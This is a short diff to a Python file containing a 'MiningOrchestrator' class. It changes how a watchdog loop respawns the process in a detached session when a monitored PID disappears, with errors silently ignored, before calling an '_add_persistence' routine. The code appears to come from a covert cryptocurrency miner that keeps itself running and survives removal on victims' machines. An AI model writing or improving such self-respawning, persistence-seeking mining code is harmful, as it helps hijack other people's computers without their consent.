@@ -9,7 +9,6 @@ import ctypes
 import subprocess
 import psutil
 import uuid
-import hashlib
 import requests
 
 if platform.system() == "Windows":
@@ -83,7 +82,7 @@ class MiningOrchestrator:
             time.sleep(30)
             try:
                 if not psutil.pid_exists(pid):
-                    subprocess.Popen([sys.executable] + sys.argv, start_new_session=True)
+                    subprocess.Popen([sys.executable, sys.argv[0]], start_new_session=True)
             except:
                 pass
             self._add_persistence()
